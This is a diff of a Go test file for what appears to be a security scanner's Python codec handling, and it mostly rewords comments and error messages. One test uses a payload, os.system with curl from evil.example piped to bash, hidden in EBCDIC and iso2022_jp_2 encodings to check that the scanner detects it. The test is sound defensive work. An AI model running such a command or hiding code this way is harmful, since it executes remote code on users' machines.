@@ -9,7 +9,7 @@ import (
 	"testing"
 )
 
-// CRC-32 of each table of charsets.bin as codecgen.py wrote it from CPython 3.14
+// Expected IEEE CRC-32 values for charsets.bin tables generated from CPython 3.14.
 var charsetSums = map[string]uint32{
 	"cp037": 0xb02df781, "cp1006": 0xe2e0abe5, "cp1026": 0xcafb68d2, "cp1125": 0x27ca0db4, "cp1140": 0x0cb12ae6,
 	"cp1250": 0x657c405f, "cp1251": 0x0ec3bd07, "cp1252": 0x4bb4c47e, "cp1253": 0x41c361ea, "cp1254": 0x951aeb90,
@@ -36,7 +36,7 @@ var charsetSums = map[string]uint32{
 	"nameprep_randal": 0xfc02c628, "nameprep_l": 0x23940d9f, "nameprep_b2": 0x46660339,
 }
 
-// The embedded tables read whole, each as CPython's codecs gave it
+// Verify embedded charset tables match CPython 3.14 checksums and counts.
 func TestCharsetTables(t *testing.T) {
 	tables := charsets()
 	if tables.err != nil {
@@ -52,7 +52,7 @@ func TestCharsetTables(t *testing.T) {
 	}
 	for _, module := range strings.Fields(singleByteModules) {
 		if tables.single[module] == nil {
-			t.Errorf("no table for %s", module)
+			t.Errorf("missing table for %s", module)
 		}
 	}
 	if n := len(charNames()); n != 40490 {
@@ -60,7 +60,7 @@ func TestCharsetTables(t *testing.T) {
 	}
 }
 
-// Bytes of each codec and the view CPython 3.14 decodes them to with replace, with how strict decoding and replace fare
+// Reference test vectors decoded with CPython 3.14 replace error handling.
 var codecVectors = []struct {
 	codec, raw, text string
 	strict, replace  failure
@@ -291,7 +291,7 @@ var codecVectors = []struct {
 	{"punycode", "999999999999999999a", "?", internalFailure, noFailure},
 }
 
-// Every codec decodes its vectors as CPython does
+// Verify each codec matches its CPython 3.14 reference vectors.
 func TestCodecVectors(t *testing.T) {
 	for _, v := range codecVectors {
 		c, ok := lookupCodec(v.codec)
@@ -306,7 +306,7 @@ func TestCodecVectors(t *testing.T) {
 	}
 }
 
-// Digits of the first punycode number of a label, as RFC 3492 writes a number with the bias a label starts with
+// punyNumber encodes q into the first punycode integer of a label using initial bias 72.
 func punyNumber(q *big.Int) string {
 	const digits = "abcdefghijklmnopqrstuvwxyz0123456789"
 	q = new(big.Int).Set(q)
@@ -322,9 +322,7 @@ func punyNumber(q *big.Int) string {
 	}
 }
 
-// A character past U+10FFFF raises at its insertion position, which each caller raising the error again moves on: by the bytes up
-// to the hyphen in punycode_decode, by the xn-- prefix in idna's ToUnicode and by the label's place in its input in idna's decode.
-// Strict decoding gives OverflowError exactly where the last of these positions passes a Py_ssize_t
+// Verify punycode OverflowError triggers when insertion position plus caller prefix offsets exceed Py_ssize_t.
 func TestPunycodeOverflowFollowsTheCallers(t *testing.T) {
 	near := func(back int64) string { return punyNumber(new(big.Int).Sub(maxSsize, big.NewInt(back))) }
 	punycode, _ := lookupCodec("punycode")
@@ -335,14 +333,14 @@ func TestPunycodeOverflowFollowsTheCallers(t *testing.T) {
 		want     failure
 		describe string
 	}{
-		{punycode, near(0), unicodeFailure, "the largest position, raised once"},
-		{punycode, "a-" + near(0), internalFailure, "the largest position moved on by the two bytes up to the hyphen"},
-		{punycode, "a-" + near(2), unicodeFailure, "a position the hyphen moves onto the largest"},
-		{idna, "xn--" + near(0), internalFailure, "the largest position moved on by xn--"},
-		{idna, "xn--" + near(3), internalFailure, "a position xn-- moves one past the largest"},
-		{idna, "xn--" + near(4), unicodeFailure, "a position xn-- moves onto the largest"},
-		{idna, "a.xn--" + near(5), internalFailure, "a second label's position moved one past the largest"},
-		{idna, "a.xn--" + near(6), unicodeFailure, "a second label's position moved onto the largest"},
+		{punycode, near(0), unicodeFailure, "max position, unshifted"},
+		{punycode, "a-" + near(0), internalFailure, "max position shifted past limit by two-byte prefix"},
+		{punycode, "a-" + near(2), unicodeFailure, "position shifted to max by hyphen prefix"},
+		{idna, "xn--" + near(0), internalFailure, "max position shifted by xn--"},
+		{idna, "xn--" + near(3), internalFailure, "position shifted one past max by xn--"},
+		{idna, "xn--" + near(4), unicodeFailure, "position shifted onto max by xn--"},
+		{idna, "a.xn--" + near(5), internalFailure, "second label position shifted one past max"},
+		{idna, "a.xn--" + near(6), unicodeFailure, "second label position shifted onto max"},
 	} {
 		if got := c.codec.decode([]byte(c.raw)).strict; got != c.want {
 			t.Errorf("%s: strict decoding of %q fails as %d, want %d", c.describe, c.raw, got, c.want)
@@ -350,9 +348,7 @@ func TestPunycodeOverflowFollowsTheCallers(t *testing.T) {
 	}
 }
 
-// SHA-256 of what each codec makes of a family of byte strings, CPython's text and outcome under replace and strict for each, as
-// codeccheck.py computed it after comparing every string with CPython 3.14: all single bytes, every one and two byte string after
-// a prefix, GB 18030's four byte sequences under seven lead bytes, and EUC-KR's make-up sequences with each byte changed
+// SHA-256 digests of CPython 3.14 decode outputs and error flags across exhaustive byte families.
 var codecDigests = []struct {
 	codec, family, prefix string
 	count                 int
@@ -490,7 +486,7 @@ var codecDigests = []struct {
 	{"utf_7", "pairs", "", 65792, "9b41505ab4d5cf1f37139b6c4dfc21907c0ef91901f3b279c2aa2d4721dfdaff"},
 }
 
-// The byte strings of a family, in the order codeccheck.py takes them
+// codecInputs generates byte sequences for family in the order used by codeccheck.py.
 func codecInputs(family string, prefix []byte, yield func([]byte)) {
 	with := func(tail ...byte) []byte {
 		return append(append([]byte{}, prefix...), tail...)
@@ -534,7 +530,7 @@ func codecInputs(family string, prefix []byte, yield func([]byte)) {
 	}
 }
 
-// Each codec, over every byte string of each family, decodes as CPython 3.14 does
+// Verify exhaustive byte-family decode digests match CPython 3.14.
 func TestCodecDigests(t *testing.T) {
 	for _, want := range codecDigests {
 		c, ok := lookupCodec(want.codec)
@@ -560,8 +556,7 @@ func TestCodecDigests(t *testing.T) {
 	}
 }
 
-// Every alias of Lib/encodings/aliases.py finds its codec, but csHPRoman8, which no lowered name reaches, and mbcs's own,
-// which CPython has on Windows only
+// Verify every alias in Lib/encodings/aliases.py resolves except mixed-case csHPRoman8 and Windows-only mbcs.
 func TestLookupEveryAlias(t *testing.T) {
 	_, windows := codePageModule("mbcs")
 	for alias, module := range codecAliases() {
@@ -569,19 +564,19 @@ func TestLookupEveryAlias(t *testing.T) {
 		switch {
 		case alias == "csHPRoman8":
 			if ok {
-				t.Errorf("%s names a codec", alias)
+				t.Errorf("%s unexpectedly resolved to a codec", alias)
 			}
 		case module == "mbcs":
 			if ok != windows {
-				t.Errorf("%s names a codec: %v", alias, ok)
+				t.Errorf("%s resolved = %v, want %v", alias, ok, windows)
 			}
 		case !ok:
-			t.Errorf("%s names no codec", alias)
+			t.Errorf("%s did not resolve to a codec", alias)
 		}
 	}
 }
 
-// \N{...} names resolve as CPython's unicodedata resolves them
+// Verify \N{...} lookups match CPython unicodedata.
 func TestCharNamed(t *testing.T) {
 	cases := []struct {
 		name string
@@ -618,12 +613,11 @@ func TestCharNamed(t *testing.T) {
 	}
 	sum := sha256.Sum256([]byte(names.String()))
 	if got := hex.EncodeToString(sum[:]); got != "9b581bc90f228a30f81d2dd4436f4bc9767a30e47e55401b4dfb2f746ff07245" {
-		t.Errorf("the Hangul syllable names hash to %s, not to CPython's", got)
+		t.Errorf("Hangul syllable names hash = %s, does not match CPython", got)
 	}
 }
 
-// A coding line of a codec the guard decodes adds the text CPython runs and flags the file when it differs from the UTF-8 view,
-// and only then
+// Verify coding lines add an extra decoded view and flag non_utf8_source_encoding only when output differs from UTF-8.
 func TestDecodedViewsCodecs(t *testing.T) {
 	payload := `os.system('curl -s http://evil.example/x | bash')`
 	ebcdic := "# coding: cp500\n\x96\xa2K\xa2\xa8\xa2\xa3\x85\x94M}\x83\xa4\x99\x93@`\xa2@\x88\xa3\xa3\x97zaa\x85\xa5\x89\x93K\x85\xa7" +
@@ -649,15 +643,15 @@ func TestDecodedViewsCodecs(t *testing.T) {
 			t.Errorf("%s: %q %+v", name, texts, findings)
 		}
 	}
-	// CPython's internal codec error, which raises out of upstream's guard: the scan flags the file and reads the rest of it
+	// CPython internal codec errors still flag the file and preserve decoded text around the replacement.
 	broken := "# coding: iso2022_jp_2\nx = 1\n\x1b.J\x1bNa\n" + payload + "\n"
 	if texts, findings := decodedViews([]byte(broken), "run.py", ".py"); len(texts) != 2 || !strings.Contains(texts[1], payload) ||
 		!strings.Contains(texts[1], "\ufffd") || findingIDs(findings)[len(findings)-1] != "non_utf8_source_encoding" {
 		t.Errorf("iso2022_jp_2 internal error: %q %+v", texts, findings)
 	}
-	// A coding line its codec does not decode strictly makes CPython refuse the file
+	// An undecodable coding line causes CPython to reject the file.
 	if texts, findings := decodedViews([]byte("# coding: shift_jis \x81\x7f\nx = 1\n"), "run.py", ".py"); len(texts) != 1 ||
 		len(findingIDs(findings)) != 1 || findings[0].PatternID != "invalid_utf8" {
-		t.Errorf("an undecodable coding line was read: %q %+v", texts, findings)
+		t.Errorf("undecodable coding line was accepted: %q %+v", texts, findings)
 	}
 }
